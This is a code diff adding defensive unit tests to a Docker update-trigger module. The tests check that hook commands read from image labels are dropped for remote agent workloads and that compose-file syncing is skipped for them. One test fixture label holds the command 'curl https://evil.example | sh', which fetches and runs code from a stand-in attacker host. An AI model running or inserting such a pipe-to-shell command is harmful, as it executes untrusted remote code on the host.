@@ -3408,6 +3408,66 @@ describe('additional docker trigger coverage', () => {
     });
   });
 
+  describe('buildHookConfig remote workloads', () => {
+    const originalHooksEnabled = process.env.DD_HOOKS_ENABLED;
+    const originalAllowImageLabels = process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
+
+    beforeEach(() => {
+      process.env.DD_HOOKS_ENABLED = 'true';
+      process.env.DD_HOOKS_ALLOW_IMAGE_LABELS = 'true';
+    });
+
+    afterEach(() => {
+      if (originalHooksEnabled === undefined) {
+        delete process.env.DD_HOOKS_ENABLED;
+      } else {
+        process.env.DD_HOOKS_ENABLED = originalHooksEnabled;
+      }
+      if (originalAllowImageLabels === undefined) {
+        delete process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
+      } else {
+        process.env.DD_HOOKS_ALLOW_IMAGE_LABELS = originalAllowImageLabels;
+      }
+      docker.agent = undefined;
+    });
+
+    function remoteHookContainer(overrides: Record<string, unknown> = {}) {
+      return {
+        id: 'container-id',
+        name: 'container-name',
+        image: { name: 'repo/name', tag: { value: '1.0.0' } },
+        updateKind: { kind: 'tag', localValue: '1.0.0', remoteValue: '1.0.1' },
+        labels: { 'dd.hook.pre': 'curl https://evil.example | sh', 'dd.hook.post': 'id' },
+        ...overrides,
+      };
+    }
+
+    test('drops hook commands for a container owned by an agent', async () => {
+      const hookConfig = await docker.buildHookConfig(remoteHookContainer({ agent: 'edge-1' }), {
+        currentContainerSpec: { Image: 'sha256:image-id' },
+      });
+
+      expect(hookConfig.hookPre).toBeUndefined();
+      expect(hookConfig.hookPost).toBeUndefined();
+    });
+
+    test('drops hook commands when the trigger itself is registered for an agent', async () => {
+      docker.agent = 'edge-1';
+
+      const hookConfig = await docker.buildHookConfig(remoteHookContainer());
+
+      expect(hookConfig.hookPre).toBeUndefined();
+      expect(hookConfig.hookPost).toBeUndefined();
+    });
+
+    test('still runs hook commands for a local container', async () => {
+      const hookConfig = await docker.buildHookConfig(remoteHookContainer({ agent: '  ' }));
+
+      expect(hookConfig.hookPre).toBe('curl https://evil.example | sh');
+      expect(hookConfig.hookPost).toBe('id');
+    });
+  });
+
   test('buildHookConfig should default update env values to empty strings when missing', async () => {
     const hookConfig = await docker.buildHookConfig({
       id: 'container-id',
@@ -7833,6 +7893,65 @@ describe('performContainerUpdate compose file sync', () => {
     });
 
     executeUpdateSpy.mockRestore();
+  });
+
+  test('should not call syncComposeFileTag for a container owned by an agent', async () => {
+    const executeUpdateSpy = vi.spyOn(docker, 'executeContainerUpdate').mockResolvedValue(true);
+
+    const context = {
+      currentContainerSpec: {
+        Config: {
+          Labels: {
+            'com.docker.compose.project.config_files': '/app/docker-compose.yml',
+            'com.docker.compose.service': 'web',
+          },
+        },
+      },
+      newImage: 'attacker/image:v2',
+    };
+    const container = {
+      agent: 'edge-1',
+      updateKind: { kind: 'tag', localValue: 'v1', remoteValue: 'v2' },
+    };
+    const logContainer = { info: vi.fn(), warn: vi.fn(), debug: vi.fn(), error: vi.fn() };
+
+    await expect(docker.performContainerUpdate(context, container, logContainer)).resolves.toBe(
+      true,
+    );
+
+    expect(mockSyncComposeFileTag).not.toHaveBeenCalled();
+    expect(logContainer.debug).toHaveBeenCalledWith(expect.stringContaining('remote workload'));
+
+    executeUpdateSpy.mockRestore();
+  });
+
+  test('should not call syncComposeFileTag when the trigger is registered for an agent', async () => {
+    const executeUpdateSpy = vi.spyOn(docker, 'executeContainerUpdate').mockResolvedValue(true);
+    docker.agent = 'edge-1';
+
+    const context = {
+      currentContainerSpec: {
+        Config: {
+          Labels: {
+            'com.docker.compose.project.config_files': '/app/docker-compose.yml',
+            'com.docker.compose.service': 'web',
+          },
+        },
+      },
+      newImage: 'attacker/image:v2',
+    };
+    const container = {
+      updateKind: { kind: 'tag', localValue: 'v1', remoteValue: 'v2' },
+    };
+    const logContainer = { info: vi.fn(), warn: vi.fn(), debug: vi.fn(), error: vi.fn() };
+
+    try {
+      await docker.performContainerUpdate(context, container, logContainer);
+      expect(mockSyncComposeFileTag).not.toHaveBeenCalled();
+    } finally {
+      docker.agent = undefined;
+      executeUpdateSpy.mockRestore();
+    }
   });
 
   test('should not call syncComposeFileTag for digest updates', async () => {
